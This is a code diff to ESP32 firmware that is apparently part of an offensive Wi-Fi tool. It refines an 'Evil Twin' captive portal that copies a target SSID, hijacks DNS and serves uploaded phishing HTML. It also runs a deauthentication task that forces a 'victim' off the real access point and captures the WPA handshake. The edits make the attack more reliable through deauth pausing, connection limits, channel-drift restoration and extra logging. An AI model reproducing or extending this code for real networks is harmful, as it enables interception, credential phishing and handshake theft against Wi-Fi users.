@@ -764,16 +764,25 @@ void PortalManager::sendPortalContent(AsyncWebServerRequest* request) {
             "text/html"
         );
         if (resp) {
-            // Let AsyncFileResponse supply the exact file Content-Length.
+            // AsyncFileResponse supplies the exact file Content-Length. Adding a
+            // second Content-Length header can produce white/stalled pages in
+            // some captive-portal browsers.
             addNoCacheHeaders(resp);
             request->send(resp);
         } else {
-            AsyncWebServerResponse* fallback = request->beginResponse(
-                200, "text/html", loadingPlaceholder());
+            NRSUITE_DEBUG_PRINTLN("PORTAL: uploaded HTML response allocation failed");
+            AsyncWebServerResponse* fallback =
+                request->beginResponse(200, "text/html", loadingPlaceholder());
             addNoCacheHeaders(fallback);
             request->send(fallback);
         }
     } else {
+        NRSUITE_DEBUG_PRINTF(
+            "PORTAL: serving placeholder complete=%s len=%u exists=%s\n",
+            _htmlComplete ? "yes" : "no",
+            (unsigned)_htmlLen,
+            (_storageMounted && StorageFs::instance().mounted() && StorageFs::instance().fs().exists(PORTAL_HTML_PATH)) ? "yes" : "no"
+        );
         AsyncWebServerResponse* resp = request->beginResponse(200, "text/html", loadingPlaceholder());
         addNoCacheHeaders(resp);
         request->send(resp);
@@ -900,15 +909,21 @@ void PortalManager::deauthTaskFn(void* pv) {
     memcpy(frame+16, self->_targetBssid, 6);
 
     uint16_t seq = 0x0010;
+    bool stationPauseLogged = false;
     while (!stopDuringGrace && self->_running) {
         // Never deauth while a station is associated to our Evil Twin AP.
         // The forced-reconnect burst is only needed while the victim is still
         // on the real target; once it connects here, continued broadcast
         // deauth traffic can knock the operator/victim back off the SoftAP.
         if (WiFi.softAPgetStationNum() > 0) {
+            if (!stationPauseLogged) {
+                stationPauseLogged = true;
+                NRSUITE_DEBUG_PRINTLN("PORTAL: deauth paused while station is associated");
+            }
             if (ulTaskNotifyTake(pdTRUE, pdMS_TO_TICKS(750)) > 0) break;
             continue;
         }
+        stationPauseLogged = false;
         // Once a complete M1/M2 pair is committed, stop forcing reconnects so
         // the Evil Twin AP remains stable for the operator to reconnect.
         if (remoteHandshakeCapture.status().handshakeReady) break;
@@ -974,13 +989,19 @@ bool PortalManager::start(const char* ssid, uint8_t channel, const uint8_t* targ
     }
     NRSUITE_DEBUG_PRINTLN("PORTAL: storage mounted");
 
-    // The upload is performed before START_PORTAL. Runtime stop() must not
+    // USB uploads may complete before START_PORTAL. Runtime stop() must not
     // discard the in-memory completion state, and the fixed file must still be
     // present after the storage remount. Rehydrate its actual size and fail
     // closed if no complete template is available.
-    if (!_htmlComplete || _htmlExpected == 0) {
-        if (error) *error = "portal HTML not ready";
-        NRSUITE_DEBUG_PRINTLN("PORTAL: HTML upload state is not complete");
+    if (!_htmlComplete) {
+        if (error) *error = "portal HTML incomplete";
+        NRSUITE_DEBUG_PRINTLN("PORTAL: HTML upload is incomplete");
+        cleanupFailedStart();
+        return false;
+    }
+    if (_htmlExpected == 0) {
+        if (error) *error = "portal HTML expected size missing";
+        NRSUITE_DEBUG_PRINTLN("PORTAL: HTML expected size is missing");
         cleanupFailedStart();
         return false;
     }
@@ -998,7 +1019,7 @@ bool PortalManager::start(const char* ssid, uint8_t channel, const uint8_t* targ
             _htmlLen = 0;
             _htmlExpected = 0;
             _htmlComplete = false;
-            if (error) *error = "portal HTML file missing";
+            if (error) *error = "portal HTML file missing after remount";
             NRSUITE_DEBUG_PRINTLN("PORTAL: HTML file missing after storage mount");
             cleanupFailedStart();
             return false;
@@ -1007,13 +1028,13 @@ bool PortalManager::start(const char* ssid, uint8_t channel, const uint8_t* targ
             _htmlLen = 0;
             _htmlExpected = 0;
             _htmlComplete = false;
-            if (error) *error = "portal HTML file too large";
-            NRSUITE_DEBUG_PRINTLN("PORTAL: stored HTML exceeds the firmware limit");
+            if (error) *error = "portal HTML file too large after remount";
+            NRSUITE_DEBUG_PRINTLN("PORTAL: stored HTML exceeds firmware limit after storage mount");
             cleanupFailedStart();
             return false;
         }
         _htmlLen = storedLen;
-        NRSUITE_DEBUG_PRINTF("PORTAL: HTML ready, stored=%u expected=%u\n",
+        NRSUITE_DEBUG_PRINTF("PORTAL: HTML ready after remount, stored=%u expected=%u\n",
                              (unsigned)_htmlLen, (unsigned)_htmlExpected);
     }
 
@@ -1033,7 +1054,11 @@ bool PortalManager::start(const char* ssid, uint8_t channel, const uint8_t* targ
         WiFi.softAPdisconnect(true);
         delay(PORTAL_AP_RESET_SETTLE_MS);
 
-        const bool apOk = WiFi.softAP(ssid, nullptr, channel);
+        // Be explicit: classic ESP32 SoftAP supports multiple stations, but
+        // keep the limit fixed rather than relying on framework defaults.
+        constexpr uint8_t PORTAL_AP_MAX_CONNECTIONS = 4;
+        const bool apOk = WiFi.softAP(
+            ssid, nullptr, channel, 0, PORTAL_AP_MAX_CONNECTIONS);
         if (!apOk) {
             NRSUITE_DEBUG_PRINTLN("PORTAL: WiFi.softAP returned false");
             if (attempt < PORTAL_AP_START_ATTEMPTS) {
@@ -1091,6 +1116,7 @@ bool PortalManager::start(const char* ssid, uint8_t channel, const uint8_t* targ
                 err = ESP_ERR_INVALID_STATE;
             } else {
                 cfg.ap.channel = channel;
+                cfg.ap.max_connection = PORTAL_AP_MAX_CONNECTIONS;
                 err = esp_wifi_set_config(WIFI_IF_AP, &cfg);
             }
         }
@@ -1179,6 +1205,7 @@ bool PortalManager::start(const char* ssid, uint8_t channel, const uint8_t* targ
     }
 
     _running = true;
+    _portalChannel = channel;
     _lastStationCount = 0;
     _lastStationCountPollMs = millis();
     if (dnsHijackEnabled) {
@@ -1361,12 +1388,30 @@ void PortalManager::update() {
     if (now - _lastStationCountPollMs < STATION_COUNT_POLL_INTERVAL_MS) return;
     _lastStationCountPollMs = now;
 
+    // The portal AP owns the channel. If a background mesh/detector path ever
+    // changes it, restore the AP channel before clients time out.
+    if (_portalChannel != 0) {
+        uint8_t primaryChannel = 0;
+        wifi_second_chan_t secondChannel = WIFI_SECOND_CHAN_NONE;
+        if (esp_wifi_get_channel(&primaryChannel, &secondChannel) == ESP_OK &&
+            primaryChannel != _portalChannel) {
+            NRSUITE_DEBUG_PRINTF(
+                "PORTAL: channel drift %u -> %u, restoring %u\n",
+                (unsigned)_portalChannel,
+                (unsigned)primaryChannel,
+                (unsigned)_portalChannel
+            );
+            esp_wifi_set_channel(_portalChannel, WIFI_SECOND_CHAN_NONE);
+        }
+    }
+
     syncVisitorsFromAp(now);
     kickIdleVisitors(now);
 
     const uint8_t count = WiFi.softAPgetStationNum();
     if (count == _lastStationCount) return;
     _lastStationCount = count;
+    NRSUITE_DEBUG_PRINTF("PORTAL: station count=%u\n", (unsigned)count);
 
     JsonDocument event;
     event["type"] = "portal_sta_count";
@@ -1419,9 +1464,8 @@ void PortalManager::stopInternal(bool releaseStorage) {
             unmountPortalStorage();
         }
     }
-    // Preserve the uploaded HTML completion state across portal runtime
-    // restarts. The backing file survives unmount/remount; resetHtml() is the
-    // explicit place that clears or replaces it.
+    // Preserve the uploaded-template completion state until resetHtml() is
+    // called by the next upload. The backing file persists across remounts.
     if (hadRuntime) {
         NRSUITE_DEBUG_PRINTF("PORTAL: stopped, AP reset/settled, heap=%lu\n",
                       (unsigned long)ESP.getFreeHeap());
